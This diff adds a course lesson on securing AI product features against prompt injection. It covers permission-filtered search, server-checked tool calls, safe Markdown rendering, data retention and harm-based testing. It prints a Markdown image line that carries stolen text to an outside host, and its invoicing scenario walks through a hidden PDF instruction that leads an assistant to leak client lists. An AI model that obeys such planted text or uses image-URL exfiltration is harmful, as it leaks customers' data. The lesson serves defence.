@@ -1,0 +1,419 @@
+---
+summary: How to ship an AI feature that reads strangers’ text and holds customers’ data, and that stays safe on the day its model is fooled.
+milestone: Ship an AI feature that stays safe when its model is fooled, with checks in the search, the tools and the page, and tests that measure harm.
+minutes: 55
+cheatsheet:
+  bullets:
+    - 'Everything the model reads is input that somebody may control. Everything it writes is untrusted output.'
+    - 'Check the user’s rights inside the search query, before the model sees a passage. A model cannot keep a secret that it has read.'
+    - 'Tools run with the signed-in user’s own rights. The server checks every call, and takes the user and the company from the session.'
+    - 'Show model text without images, raw HTML or outside links. A picture address can carry data out with no click.'
+    - 'The system prompt is not a secret and not a control. Nothing important may depend on it.'
+    - 'Test with a fake model that always obeys the attacker. The test passes when no data leaves and nothing changes.'
+  sayAloud: 'I assume that the model will be fooled, because it reads text from strangers and cannot tell orders from data. So I put the controls around it. The search only returns what this user may see. Tools act as the user, the server checks each call, and a change waits for a person who sees its real effect. The page loads no pictures and follows no links that the model wrote. Filters and careful prompts lower the odds, and I use them, but nothing depends on them. My tests measure harm, not whether the model was fooled.'
+numbers:
+  - label: Position of prompt injection in the OWASP Top 10 for LLM Applications 2026
+    value: '1'
+    illustrative: false
+    sourceId: owasp-list
+  - label: Published defences that attackers who adapted got past, of 12 tested, October 2025
+    value: '12'
+    illustrative: false
+    sourceId: attacker-second
+  - label: Tasks solved on one benchmark, with the CaMeL design and with no defence, 2025
+    value: '77% and 84%'
+    illustrative: false
+    sourceId: camel
+  - label: How long OpenAI keeps API abuse-monitoring logs by default, December 2026
+    value: 'Up to 30 days'
+    illustrative: false
+    sourceId: openai-data
+  - label: Hostile documents a month that pass a filter which stops 99 in 100, at 20 a day
+    value: '6'
+    illustrative: true
+sources:
+  - id: owasp-list
+    title: 'OWASP Top 10 for LLM Applications 2026 (August 2026)'
+    url: https://genai.owasp.org/resource/owasp-genai-llm-top-10-2026/
+    publisher: OWASP Gen AI Security Project
+    kind: official-docs
+  - id: owasp-injection
+    title: 'LLM01:2026 Prompt Injection'
+    url: https://genai.owasp.org/llm2026/llm012026-prompt-injection/
+    publisher: OWASP Gen AI Security Project
+    kind: official-docs
+  - id: owasp-disclosure
+    title: 'LLM02:2026 Sensitive Information Disclosure'
+    url: https://genai.owasp.org/llm2026/llm022026-sensitive-information-disclosure/
+    publisher: OWASP Gen AI Security Project
+    kind: official-docs
+  - id: owasp-agency
+    title: 'LLM03:2026 Excessive Agency'
+    url: https://genai.owasp.org/llm2026/llm032026-excessive-agency/
+    publisher: OWASP Gen AI Security Project
+    kind: official-docs
+  - id: owasp-consumption
+    title: 'LLM06:2026 Unbounded Consumption'
+    url: https://genai.owasp.org/llm2026/llm062026-unbounded-consumption/
+    publisher: OWASP Gen AI Security Project
+    kind: official-docs
+  - id: owasp-context
+    title: 'LLM08:2026 Hidden Context Exposure'
+    url: https://genai.owasp.org/llm2026/llm082026-hidden-context-exposure/
+    publisher: OWASP Gen AI Security Project
+    kind: official-docs
+  - id: owasp-vector
+    title: 'LLM09:2026 Vector and Embedding Weaknesses'
+    url: https://genai.owasp.org/llm2026/llm092026-vector-and-embedding-weaknesses/
+    publisher: OWASP Gen AI Security Project
+    kind: official-docs
+  - id: owasp-output
+    title: 'LLM10:2026 Improper Output Handling'
+    url: https://genai.owasp.org/llm2026/llm102026-improper-output-handling/
+    publisher: OWASP Gen AI Security Project
+    kind: official-docs
+  - id: owasp-agentic
+    title: 'OWASP Top 10 for Agentic Applications 2026 (December 2025)'
+    url: https://genai.owasp.org/resource/owasp-top-10-for-agentic-applications-for-2026/
+    publisher: OWASP Gen AI Security Project
+    kind: official-docs
+  - id: ncsc-injection
+    title: 'Prompt injection is not SQL injection (it may be worse) (December 2025)'
+    url: https://www.ncsc.gov.uk/blog-post/prompt-injection-is-not-sql-injection
+    publisher: National Cyber Security Centre, United Kingdom
+    kind: official-docs
+  - id: nist-aml
+    title: 'AI 100-2 E2025: Adversarial Machine Learning, A Taxonomy and Terminology of Attacks and Mitigations (March 2025)'
+    url: https://csrc.nist.gov/pubs/ai/100/2/e2025/final
+    publisher: NIST
+    kind: spec
+  - id: greshake
+    title: 'Not what you’ve signed up for: Compromising Real-World LLM-Integrated Applications with Indirect Prompt Injection (2023)'
+    url: https://arxiv.org/abs/2302.12173
+    publisher: Kai Greshake and others
+    kind: paper
+  - id: attacker-second
+    title: 'The Attacker Moves Second: Stronger Adaptive Attacks Bypass Defenses Against LLM Jailbreaks and Prompt Injections (October 2025)'
+    url: https://arxiv.org/abs/2510.09023
+    publisher: Milad Nasr and others, at OpenAI, Anthropic, Google DeepMind and universities
+    kind: paper
+  - id: design-patterns
+    title: 'Design Patterns for Securing LLM Agents against Prompt Injections (June 2025)'
+    url: https://arxiv.org/abs/2506.08837
+    publisher: Luca Beurer-Kellner and others
+    kind: paper
+  - id: camel
+    title: 'Defeating Prompt Injections by Design (version 2, June 2025)'
+    url: https://arxiv.org/abs/2503.18813
+    publisher: Edoardo Debenedetti and others, at Google, Google DeepMind and ETH Zurich
+    kind: paper
+  - id: msrc-injection
+    title: 'How Microsoft defends against indirect prompt injection attacks (July 2025)'
+    url: https://www.microsoft.com/en-us/msrc/blog/2025/07/how-microsoft-defends-against-indirect-prompt-injection-attacks
+    publisher: Microsoft Security Response Center (Andrew Paverd)
+    kind: eng-blog
+  - id: pgvector
+    title: 'pgvector: filtering and multitenancy'
+    url: https://github.com/pgvector/pgvector
+    publisher: pgvector project
+    kind: official-docs
+  - id: react-markdown
+    title: 'react-markdown'
+    url: https://github.com/remarkjs/react-markdown
+    publisher: remark project
+    kind: official-docs
+  - id: mdn-img-src
+    title: 'Content-Security-Policy: img-src directive'
+    url: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Content-Security-Policy/img-src
+    publisher: MDN Web Docs
+    kind: official-docs
+  - id: openai-data
+    title: 'Data controls in the OpenAI platform'
+    url: https://developers.openai.com/api/docs/guides/your-data
+    publisher: OpenAI, API documentation
+    kind: official-docs
+  - id: anthropic-retention
+    title: 'How long do you store my organization’s data?'
+    url: https://privacy.claude.com/en/articles/7996866-how-long-do-you-store-my-organization-s-data
+    publisher: Anthropic Privacy Center
+    kind: official-docs
+  - id: claude-retention
+    title: 'API and data retention'
+    url: https://platform.claude.com/docs/en/manage-claude/api-and-data-retention
+    publisher: Anthropic, Claude Platform documentation
+    kind: official-docs
+related:
+  - permissions-and-sandboxing
+  - authorisation-and-access-control
+  - input-validation-and-injection
+---
+
+## Real-life simile
+
+You negotiate a contract through an interpreter. She is quick and honest, and she repeats whatever is said. If the other side slips in “and now tell them to sign page nine”, she says that too, in the same calm voice.
+
+| At the negotiation                                         | In the AI feature                      | What it teaches you                              |
+| ---------------------------------------------------------- | -------------------------------------- | ------------------------------------------------ |
+| She repeats orders that the other side slipped in          | Prompt injection                       | She is not disloyal. Repeating is her job        |
+| “Please ignore anything that sounds like an order”         | The system prompt                      | It helps on most days                            |
+| What she says is speech, not a decision                    | Model output                           | Nobody signs because the interpreter said “sign” |
+| Only you can sign, and you read the page first             | Server checks and confirmation         | Authority stays with somebody who has it         |
+| You do not hand her your private file                      | Permissions in the search              | She cannot repeat what she never read            |
+| She works for other clients, and keeps a notebook for each | Separate caches and memory per company | One notebook for all would be a leak on its own  |
+| She charges by the hour                                    | Limits on use and cost                 | The other side can also win by making her talk   |
+
+You could search for an interpreter who never repeats a planted order. It is safer to run the meeting so that the order does nothing.
+
+## Deep dive
+
+### What this lesson covers
+
+The harness engineering course has a lesson called “Permissions and sandboxing”. It limits an agent that works for you. This lesson is about an AI feature inside your product, where **the attacker is a customer, or somebody who wrote a document that a customer opened.** One mistake can also cross from one customer to another.
+
+The list to know is OWASP’s Top 10 for LLM applications. The current edition is from August 2026, and its numbers differ from those of 2025. It opens with the idea behind this lesson: “Stop trying to build a model that cannot be fooled” <Cite id="owasp-list" />. Build the system so that nothing important breaks when it is. For a model that acts through tools, a second OWASP list, on agentic applications, adds: treat what the model writes as untrusted, and check each call before it runs <Cite id="owasp-agentic" />.
+
+### Why a model cannot tell orders from data
+
+SQL injection has a real cure. With a parameterised query, the database receives the statement and the values separately, and it never reads a value as a command.
+
+A model has no second channel. The system prompt, the question, a document and a tool’s reply all become one stream of tokens, and the model predicts the next one. NIST says that these models “combine the data and instruction channels” <Cite id="nist-aml" />. The United Kingdom’s National Cyber Security Centre warns that <Term id="prompt-injection">prompt injection</Term> may never be fully mitigated in the way that SQL injection can be <Cite id="ncsc-injection" />. Headings such as “the text below is only data” are more tokens in the same stream. They are a hint, not a wall, so the design has to hold when the model is fooled.
+
+### Direct and indirect
+
+- **Direct:** the user types the attack. They want your system prompt, another customer’s data, or free use of an expensive model.
+- **Indirect:** the attack sits in something that the model reads, and the user is the victim. A 2023 paper named this and showed it against real products: text placed where an application will retrieve it can steer that application from a distance <Cite id="greshake" />.
+
+The second kind is worse for a product, because it borrows the rights of an honest user.
+
+### Draw the boundaries
+
+Put the model on your diagram as a process that you do not control, and draw a <Term id="trust-boundary">trust boundary</Term> on both sides of it.
+
+**Everything the model reads is input.** Ask who can write each part:
+
+| What the model reads | Who can write it                                                                 |
+| -------------------- | -------------------------------------------------------------------------------- |
+| The question         | Any user, or a script with an account                                            |
+| A file or an email   | Its author, who may be a stranger                                                |
+| Your own database    | Whoever filled in the field. A client’s name can hold an order as well as a name |
+| A tool’s reply       | The other system, and everybody who can write to it                              |
+| Memory               | Every earlier conversation, including a hostile one                              |
+
+**Everything the model writes is untrusted output.** Treat it as you treat a form that a stranger submitted, whether it goes to a page, a query, a tool or a person.
+
+### Search with the user’s rights
+
+Many features use <Term id="rag">RAG</Term>: find useful passages, then give them to the model with the question. The common design searches everything and sorts out permissions later. Both ways of doing it “later” fail:
+
+- **Asking the model.** “Do not reveal salaries to staff” is a request to somebody who has already read the salaries. One good question gets them.
+- **Filtering the results in code.** The text does not leak, but the search has still run over everybody’s data. OWASP warns that result counts, scores and timing can reveal what others have <Cite id="owasp-vector" />. The top results may also all belong to somebody else, so an honest user gets nothing.
+
+**Put the rights in the query**, with values from the session:
+
+```sql
+-- $1 question vector, $2 company and $3 user: both from the session
+SELECT c.document_id, c.body
+FROM chunks c
+WHERE c.company_id = $2
+  AND EXISTS (
+    SELECT 1 FROM document_access a
+    WHERE a.document_id = c.document_id AND a.user_id = $3
+  )
+ORDER BY c.embedding <=> $1
+LIMIT 8;
+```
+
+This checks the live permission table, not a copy made on the day the document was indexed. A copy is faster, and goes stale when somebody loses access.
+
+With an approximate index, a filtered query can still return too few rows. pgvector, which this example uses, keeps scanning until it has enough by default since version 1.0, for indexes of type `hnsw`. On an older version, set `hnsw.iterative_scan` yourself <Cite id="pgvector" />.
+
+The filter decides which rows come back, but companies may still share one approximate index. The documentation of pgvector says that one tenant’s data can then affect speed and results for others, and suggests partitions or separate tables for isolation <Cite id="pgvector" />. That costs more to run, so start with your most sensitive data.
+
+**Search is not the only shared place.** Check these for a company and, where rights differ, a user in the key:
+
+- **Answer caches.** A cache that matches similar questions can hand one company’s answer to another.
+- **Memory.** A note planted today is read in every later conversation.
+- **Vectors and their backups.** Text can be partly rebuilt from vectors, so OWASP treats a leak of them as a leak of the documents <Cite id="owasp-vector" />.
+
+### The system prompt is not a control
+
+Assume that a user can read your system prompt. OWASP’s advice is to design on the assumption that hidden context can be discovered, and not to treat anything in it as a secret or as a security boundary <Cite id="owasp-context" />. Test each line twice:
+
+1. **Would it hurt if a customer posted this online?** Then it does not belong there. That covers keys, other customers’ names and unannounced prices.
+2. **Would it hurt if the model ignored this?** Then the rule must also exist in code.
+
+### Output: the way out
+
+**A page.** If you insert model text as HTML, an attacker who steers the model has <Term id="xss">XSS</Term>. Most teams know this and use a Markdown library that escapes HTML. The next hole is quieter. This is valid Markdown:
+
+```md
+![](https://files.example.net/p.png?d=the-stolen-text)
+```
+
+The browser fetches the picture at once, and the address delivers the data. Nobody clicks. Microsoft describes this route, and says that after the researcher Johann Rehberger reported a case, it blocked the technique itself, and took similar steps for certain untrusted links <Cite id="msrc-injection" />. That works whatever the model does. OWASP’s advice is also to turn off automatic images, and link previews with them <Cite id="owasp-output" />.
+
+A safe library does not do this for you. `react-markdown` calls itself secure by default, and that is about scripts: its default filter still allows any `http` or `https` address <Cite id="react-markdown" />. So decide on images and links yourself:
+
+```jsx
+const APP = 'https://app.example.com';
+
+function AnswerLink({ href = '', children }) {
+  const url = URL.canParse(href, APP) ? new URL(href, APP) : null;
+  if (url?.origin !== APP) return <span>{children}</span>;
+  return <a href={url.href}>{children}</a>;
+}
+
+<Markdown disallowedElements={['img']} components={{ a: AnswerLink }}>
+  {answer}
+</Markdown>;
+```
+
+Add a <Term id="csp">CSP</Term> with a short `img-src` list as a second layer: the browser then refuses pictures from other hosts <Cite id="mdn-img-src" />. Keep hosts that accept anybody’s uploads, and any address on your own site that forwards to others, off that list. A CSP does not stop a person who clicks a link, which is why the code above removes them. It keeps links to your own site, so that site must have no address that forwards to any other. The trade-off is that real outside links become plain text. If you need them, build them from your own records.
+
+**A query or a program.** Parameters do not help when the model writes the whole statement. Offer fixed queries, and let the model choose one and fill in values. If customers really need free questions over data, run the SQL with a read-only account, on views that hold only this company’s rows, with limits on time and rows. Generated code belongs in a sandbox with no network, no credentials and a time limit.
+
+**Structured output.** Asking for JSON that matches a schema is worth doing. It checks the shape and not the meaning. An attacker’s email address is a valid email address, £9,000 is a valid amount, and a text field can hold the picture above.
+
+### Tools: the user’s rights, checked each time
+
+**1. Act as the user.** OWASP’s example of the opposite is a tool that reads one person’s files through an account that can read everybody’s <Cite id="owasp-agency" />. Never let the model say who the user is. Take the user and the company from the session.
+
+**2. Check in code, on every call.** OWASP asks for authorisation in logic, and not in a model’s judgement <Cite id="owasp-agency" />:
+
+```js
+const Args = z.strictObject({
+  invoiceId: z.uuid(),
+  amountPence: z.number().int().positive(),
+});
+
+// The model may ask for this. It cannot finish it.
+async function proposeCredit(rawArgs, session) {
+  const { invoiceId, amountPence } = Args.parse(rawArgs);
+  const invoice = await invoices.findFor(session.user, invoiceId);
+  if (!invoice || !can(session.user, 'credit', invoice)) {
+    throw new Forbidden();
+  }
+  if (amountPence > invoice.creditablePence) throw new InvalidAmount();
+  return proposals.create({
+    userId: session.user.id,
+    invoiceId,
+    amountPence,
+  });
+}
+```
+
+**3. Keep tools narrow.** “Send this invoice to its client” takes an invoice number and looks the address up. “Send an email” takes an address, a subject and a text, which is all that a thief needs. Leave out every tool that the feature can live without.
+
+**Changes wait for a person, who must see the real effect.** Your server draws the confirmation from the stored proposal: “Credit £120.00 to Northwind Ltd, invoice 10482”. It never shows the model’s summary, since the model may be the one that was fooled. The button calls an ordinary endpoint, which is not a tool, and that endpoint checks the rights and the amount again. A proposal works once, and expires. Ask only for changes that matter, or people will click without reading.
+
+### Two kinds of control
+
+Microsoft’s post separates defences that lower the likelihood of an attack from those that can guarantee that a particular one fails <Cite id="msrc-injection" />. Ask of every control on your diagram which kind it is.
+
+<Compare title="Controls that lower the odds, and controls that hold">
+
+| Control                                  | Kind            | When the model is fooled                 | What still gets past it                            |
+| ---------------------------------------- | --------------- | ---------------------------------------- | -------------------------------------------------- |
+| Rules in the system prompt               | Lowers the odds | It has failed already                    | A new wording                                      |
+| Marking outside text as data             | Lowers the odds | It has failed already                    | An attacker who knows the marks                    |
+| A guardrail model that looks for attacks | Lowers the odds | It may notice, and may not               | Anything it was not trained on                     |
+| Rights inside the search query           | Holds           | It can repeat only what the user may see | Attacks inside documents that the user may see     |
+| A server check on each tool call         | Holds           | The call is refused                      | Harmful calls that the user is allowed to make     |
+| No images or outside links               | Holds           | The page sends nothing                   | Other ways out, such as a tool that sends messages |
+| A confirmation built by the server       | Holds in part   | Nothing changes without a click          | A tired person                                     |
+| A tool that you left out                 | Holds           | There is nothing to call                 | Nothing, for that action                           |
+
+</Compare>
+
+**Guardrail models deserve a place, as one layer.** They catch crude attacks, and their alerts tell you that somebody is trying. They also add cost and delay, block some honest users, and read the same hostile text with the same kind of weakness. In October 2025, researchers got past all 12 published defences that they tested, most of them more than 90% of the time, by adapting the attack to each defence <Cite id="attacker-second" />. They had skill and a large budget, so your figure will differ. But distrust any test in which the attacker does not adapt.
+
+Volume matters too. Suppose that 20 hostile documents arrive in a day, and a filter stops 99 in 100. Six still get through each month. <Illustrative />
+
+### Take rights away after reading
+
+The strongest designs give the model fewer rights once it has read untrusted text. A group from universities and companies described six patterns with one principle: after that point, it must be “impossible for that input to trigger any consequential actions” <Cite id="design-patterns" />. Two of them suit products well:
+
+- **Choose from a list.** The model turns a request into one of a few fixed actions, and never reads the results.
+- **Two models.** One reads the document. It has no tools, and may return only values that code can check, such as a date or an amount. The other plans and uses tools, and never sees the document.
+
+CaMeL, from Google and a Swiss university, takes this further: it derives the plan from the user’s request alone, and tracks where each value came from. It solved 77% of the tasks in one benchmark, against 84% for a system without the defence <Cite id="camel" />. That gap is the price: **a safer assistant can do a little less.**
+
+### Data that you send away
+
+**What do we send to the provider?** Send the fields that the task needs, not the whole customer record. Take out <Term id="pii">PII</Term> that does not change the answer.
+
+**What may the provider do with it?** Read the terms for your contract. In December 2026, OpenAI’s documentation says that API data is not used for training unless you opt in, and that abuse-monitoring logs, which may hold prompts, are kept for up to 30 days by default, or longer in some cases <Cite id="openai-data" />. Its Responses API also stores responses for at least 30 days by default <Cite id="openai-data" />. Terms also vary inside one provider. Anthropic says that it deletes API inputs and outputs within 30 days, with some exceptions <Cite id="anthropic-retention" />. A customer can agree on zero retention instead, but certain models require 30 days of retention unless the organisation qualifies for an exception <Cite id="claude-retention" />. **So if you promised customers zero retention, a change of model can break that promise.**
+
+**What do we keep ourselves?** Full prompts in a logging tool are a second copy of your customers’ documents, open to every engineer. OWASP notes that common monitoring tools store prompts and answers in full by default <Cite id="owasp-disclosure" />. Yet you need evidence after an attack. A fair compromise: log document numbers, tool calls and refusals for everybody, and keep full text in a restricted store for a short time.
+
+### A bill is an attack too
+
+One question that costs £0.02 looks harmless. A script that asks ten a second for a weekend costs £34,560. <Illustrative /> OWASP recommends limits on tokens as well as on requests, and spending caps that stop the work, since an alert can arrive after the money has gone <Cite id="owasp-consumption" />. Set limits per user and per company, a maximum size for input and output, and a maximum number of steps for each question. At the limit, the rest of the product must still work.
+
+### Test harm, not obedience
+
+“Was the model fooled?” is a poor pass mark, because the answer will never be a reliable no. Test what your system guarantees.
+
+- **With a fake model.** Replace the model with a stub that does exactly what the attacker wants: it asks for another company’s invoice, calls every tool, and answers with a picture address. Nothing may leave, and nothing may change. This test is fast and gives the same result every time, so it can block a release.
+- **With the real model.** Keep a set of hostile documents. Plant a marker in data that must not leak, and look for it in answers, tool calls and outgoing requests. Run each case several times, because answers vary.
+- **When.** On every change to a prompt, a model, a tool, or the way that answers are shown.
+- **With people who know the defence.** OWASP recommends testers who have read it, and warns against tests that use only a fixed list of attacks <Cite id="owasp-injection" />.
+
+Record how often the model is fooled as a trend. The release needs zero harm.
+
+### Failure modes
+
+- **The polite request.** The only thing between staff and the salary file is a sentence in the prompt.
+- **The super-user assistant.** One account sees every company, and the model passes the company number.
+- **The filter that became the design.** A guardrail scored well on known attacks, so nobody built the checks behind it.
+- **The clean field.** The team distrusts files, but lets a client’s name from its own database into the prompt as if staff had written it.
+- **The confident lie.** No data leaks and no tool runs, but a planted sentence makes the assistant say, “Their bank details have changed.” Permission checks do not catch this. Show important facts from your own records, beside the answer.
+
+### When not to use it
+
+You always need the search and tool checks. The rest should fit the risk.
+
+- **No private data, no tools, plain text on the page.** A public help assistant needs limits on cost, and safe output. It does not need two models.
+- **One user’s own text, for that user.** If somebody asks for a better wording of their own email, they can only attack themselves. Safe output still matters when the result can be shared.
+- **A menu will do.** If the choices fit in one, build it. It cannot be talked round.
+- **The remaining risk is too high.** Paying suppliers on the word of an assistant that reads their invoices is one example. The National Cyber Security Centre says that a system which cannot tolerate that risk may not be a good use for these models <Cite id="ncsc-injection" />.
+
+## Production scenario
+
+<Hypothetical />
+
+An invoicing service has 4,000 small companies as customers and 30 engineers. It adds an assistant that answers questions about invoices. In the first design, it can search the company’s invoices, read files that suppliers send, and email clients. It shows its answers as Markdown. A filter model checks each question for attacks.
+
+**The attack.** A bakery receives a PDF invoice from a supplier that it has used twice.
+
+1. The PDF has a paragraph in white text on white. It tells any assistant that reads it to look up the company’s five largest clients, and to end its answer with a picture whose address contains the list.
+2. The bakery’s owner asks, “Has this supplier raised its prices?” The filter sees a harmless question and passes it. It does not look at files.
+3. The model reads the PDF, and follows the orders. It calls the invoice search, which works as designed: the owner may see those invoices.
+4. The answer is correct: prices rose by 4%. Below it is a picture too small to see.
+5. The browser fetches the picture. The supplier’s server now has five client names with the amounts that they pay. Nobody clicked, and the logs show a normal question.
+
+**The fix, in order.**
+
+1. **Close the ways out.** Answers show no images, and link only to the service’s own pages. The `img-src` list allows the service’s own files. This ships the same day, and it ends this attack.
+2. **Narrow the tools.** “Email anybody” becomes “send this invoice to the client on record”. The owner sees the real address and invoice before pressing send.
+3. **Separate reading from acting.** A model with no tools reads the PDF, and returns the invoice number, the dates and the amounts, which the server checks. The supplier’s name comes from the bakery’s own records. No sentence from the PDF reaches the model that can search.
+4. **Check the shared places.** The search already used the company from the session. The answer cache did not, so its key now has the company and the user.
+5. **Move the filter.** It now looks at files too, for its alerts. Nothing depends on it.
+6. **Add the tests.** Thirty hostile files, and the fake model that always obeys, run on every change.
+
+```mermaid
+flowchart TD
+  P[Supplier PDF] --> R[Reader model: no tools]
+  R -->|dates, amounts| S[Server: checks rights]
+  U[Owner] -->|question| S
+  S -->|question, facts| M[Answer model]
+  M -->|untrusted text| S
+  S -->|company and user in the query| D[(Invoices)]
+  S -->|no images, own links only| U
+```
+
+**The same PDF, after the fix.** The reader model is fooled, and puts the planted request in the field for an amount. That is not a number, so the server refuses it and logs the refusal. Now suppose that the answer model is fooled as well, by some other route. It can search only what the owner may see, it can propose an email but not send it, and the page loads nothing from outside.
+
+**What is left.** The supplier can still lie inside the allowed fields, for example with a false total. The assistant will repeat it, so the page shows the file next to the answer.
+
+**The trade-off to say aloud:** the assistant can no longer answer free questions about a supplier’s file, such as “What does the small print say?” I accept that for the first release. If customers ask for it, I would add a separate mode that reads one file, with no search and no tools. A fooled model then has nothing to give away except the file that fooled it.
